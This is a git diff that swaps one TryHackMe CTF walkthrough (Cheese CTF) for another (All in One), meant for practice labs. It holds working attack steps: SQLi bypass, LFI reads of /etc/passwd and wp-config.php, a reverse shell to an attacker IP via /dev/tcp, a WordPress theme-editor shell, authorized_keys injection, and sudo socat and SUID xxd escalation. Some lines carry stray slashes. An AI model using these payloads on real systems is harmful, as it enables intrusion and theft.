@@ -1,59 +1,71 @@
-# Cheese CTF — TryHackMe
+# All in One — TryHackMe
 
-**Room:** [Cheese CTF](https://tryhackme.com/room/cheesectfv10)  
+**Room:** [All in One](https://tryhackme.com/room/allinonemj)  
 **Difficulty:** Easy  
 **Status:** Done  
-**Date:** 2026-12-18  
-**Target:** `10.112.184.162`  
+**Date:** 2026-12-19  
+**Target:** `10.114.186.28`  
 **Attacker tun0:** `192.168.132.73`
 
 ---
 
 ## Summary
 
-Full chain: **SQLi auth bypass → LFI → PHP Filter Chain RCE → SSH via writable `authorized_keys` → systemd timer + SUID `xxd` → root**.
+Full chain: **WordPress enumeration → Mail Masta LFI → `wp-config.php` leak → WP admin login → Theme Editor RCE (`www-data`) → MySQL private file → SSH as `elyana` → `sudo socat` → root**.
 
 ---
 
 ## 1. Enumeration
 
-- Target: `http://10.112.184.162/login.php`
-- Web server: Apache 2.4.41
-- OS: Linux Ubuntu 19.10/20.04/20.10
-- DBMS: MySQL >= 5.0.12 (MariaDB fork)
-
----
-
-## 2. SQL Injection — Auth Bypass
-
-`login.php` filters the word `OR`, but `||` is not filtered.
-
-```http
-POST /login.php
-username=admin'||'1'='1&password=x
+```bash
+/gobuster dir -u http://10.114.186.28/ -w /usr/share/wordlists/dirb/common.txt -t 50
+gobuster dir -u http://10.114.186.28/wordpress -w /usr/share/wordlists/dirb/common.txt -t 50
 ```
 
-Successful bypass leads to the admin panel (Orders, Messages, Users).
-
-> Note: time-based blind SQLi in `username` also works (MySQL `SLEEP`), but it is slow and leads to a dead end: DB user `comte@localhost` has only `USAGE` privilege, the only database is `users` with one table `users` (id, username, password), and the MD5 hash `5b0c2e1b4fe1410e47f26feff7f4fc4c` for `comte` was not cracked by sqlmap, John (rockyou + rules), or hashes.com.
-
----
-
-## 3. LFI
-
-Found `secret-script.php?file=` — passed directly to `include()` without filtering.
+Found `/wordpress`. WordPress enumeration:
 
 ```bash
-curl "http://10.112.184.162/secret-script.php?file=/etc/passwd"
+wpscan --url http://10.114.186.28/wordpress -e u,ap
 ```
 
-Confirmed local file read (`comte`, `root` in `/etc/passwd`).
+- User: `elyana`
+- Plugin: `mail-masta`
 
 ---
 
-## 4. PHP Filter Chain → RCE
+## 2. LFI in Mail Masta
 
-Tool: [synacktiv/php_filter_chain_generator](https://github.com/synacktiv/php_filter_chain_generator)
+`mail-masta` has LFI in `count_of_send.php`:
+
+```bash
+curl "http://10.114.186.28/wordpress/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd"
+```
+
+Read `wp-config.php` with PHP filter:
+
+```bash
+/curl "http://10.114.186.28/wordpress/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=php://filter/convert.base64-encode/resource=/var/www/html/wordpress/wp-config.php"
+```
+
+Decode base64 and extract DB credentials:
+
+```
+DB_USER: elyana
+DB_PASSWORD: H@ckme@123
+DB_NAME: wordpress
+```
+
+---
+
+## 3. WordPress Admin → RCE
+
+Login at `http://10.114.186.28/wordpress/wp-admin` with `elyana:H@ckme@123`.
+
+Use **Appearance → Theme Editor → 404.php** to upload `php-reverse-shell.php`, then trigger it:
+
+```
+http://10.114.186.28/wordpress/?p=99999
+```
 
 Listener:
 
@@ -61,89 +73,49 @@ Listener:
 nc -lvnp 4444
 ```
 
-Generate and send payload (attacker tun0 IP `192.168.132.73`):
-
-```bash
-python3 php_filter_chain_generator.py --chain "<?php exec('/bin/bash -c \"bash -i >& /dev/tcp/192.168.132.73/4444 0>&1\"'); ?>" | grep "^php" > payload.txt
-
-curl "http://10.112.184.162/secret-script.php?file=$(cat payload.txt)"
-```
-
 Result: reverse shell as `www-data`.
 
-> If the URL is truncated (`curl: (52) Empty reply`), lower MTU on `tun0` (e.g. `sudo ip link set dev tun0 mtu 1200`) or first test a short payload `<?php system("id");?>`.
+---
+
+## 4. www-data → elyana
+
+Find hidden `elyana` password in MySQL config:
+
+```bash
+cat /etc/mysql/conf.d/private.txt
+```
+
+SSH and read user flag:
+
+```bash
+ssh elyana@10.114.186.28
+cat /home/elyana/user.txt
+```
+
+`user.txt` is base64-encoded — decode with `base64 -d`.
 
 ---
 
-## 5. www-data → comte
-
-`/home/comte/.ssh/authorized_keys` is world-writable (`-rw-rw-rw-`).
+## 5. elyana → root
 
 ```bash
-ls -la /home/comte/.ssh/authorized_keys
-echo "ssh-rsa AAAAB3... parot@parrot" >> /home/comte/.ssh/authorized_keys
+/sudo -l
 ```
 
-From attacker:
+```
+(ALL) NOPASSWD: /usr/bin/socat
+```
+
+Exploit via GTFOBins:
 
 ```bash
-ssh -i ~/.ssh/id_rsa comte@10.112.184.162
-cat /home/comte/user.txt
+sudo socat stdin exec:/bin/sh
+whoami
+cd /root
+cat root.txt
 ```
 
----
-
-## 6. comte → root (systemd timer + SUID xxd)
-
-```bash
-sudo -l
-```
-
-```
-(ALL) NOPASSWD: /bin/systemctl daemon-reload
-(ALL) NOPASSWD: /bin/systemctl restart exploit.timer
-(ALL) NOPASSWD: /bin/systemctl start exploit.timer
-(ALL) NOPASSWD: /bin/systemctl enable exploit.timer
-```
-
-Unit files:
-
-```bash
-cat /etc/systemd/system/exploit.service
-cat /etc/systemd/system/exploit.timer
-```
-
-exploit.service` copies `/usr/bin/xxd` to `/opt/xxd` and sets SUID.  
-`exploit.timer` is world-writable but broken — missing `OnBootSec`.
-
-Fix timer:
-
-```ini
-[Unit]
-Description=Exploit Timer
-
-[Timer]
-OnBootSec=3s
-
-[Install]
-WantedBy=timers.target
-```
-
-Reload and start:
-
-```bash
-sudo /bin/systemctl daemon-reload
-sudo /bin/systemctl enable exploit.timer
-sudo /bin/systemctl start exploit.timer
-sleep 3
-ls -la /opt/xxd
-```
-
-Read root flag via SUID `xxd`:
-
-```bash
-/opt/xxd -p /root/root.txt | xxd -r -p
-```
+`root.txt` is also base64-encoded — decode to get the flag.
 
 ---
 
@@ -151,18 +123,19 @@ Read root flag via SUID `xxd`:
 
 | Flag | Value |
 |---|---|
-| user.txt | `THM{9f2ce3df1beeecaf695b3a8560c682704c31b17a}` |
-| root.txt | `THM{dca7548609481080f7af4b7b0a929b11e5e0167c}` |
+| user.txt | `THM{49jg666alb5e76shrusn49jg666alb5e76shrusn}` |
+| root.txt | `THM{uen2wigbuem2wigb68sn2lospi868sn2lospi8}` |
 
-![user flag](screenshots/user-flag.png)
-![root flag](screenshots/root-flag.png)
+![user flag](screenshots/user.png)
+![root flag](screenshots/root.png)
 
 ---
 
-## Key Takeaways
+/## Key Takeaways
 
-- `OR` filter bypass with `||` in SQLi.
-- LFI to RCE via PHP filter chains when `include()` is unfiltered.
-- Writable `authorized_keys` → lateral movement to `comte`.
-- Writable systemd timer + root-owned service → SUID `xxd` → root.
-- SQLi path was a dead end: `USAGE` privilege, no other DBs, uncracked MD5.
+- WordPress plugin `mail-masta` LFI → `wp-config.php` leak.
+- Reused DB credentials for WP admin.
+- Theme Editor for RCE.
+- Hidden password in MySQL config for lateral movement.
+- `sudo socat` → root via GTFOBins.
+- Flags are base64-encoded.
